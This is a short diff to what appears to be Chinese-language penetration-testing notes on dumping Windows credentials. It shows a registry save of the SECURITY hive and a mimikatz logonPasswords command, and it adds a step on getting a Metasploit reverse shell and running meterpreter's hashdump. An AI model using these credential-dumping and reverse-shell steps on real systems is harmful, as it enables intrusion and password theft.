@@ -34,3 +34,7 @@ SECURITY `reg save hklm\security security.hive`
 `mimikatz # sekurlsa::logonPassword`
 
 
+10 .MSF反弹hashdump及mimikatz获取方法
+    通过MSF生成反弹shell或直接溢出获取反弹shell， 在meterpreter 下执行 hashdump即可 。
+
+
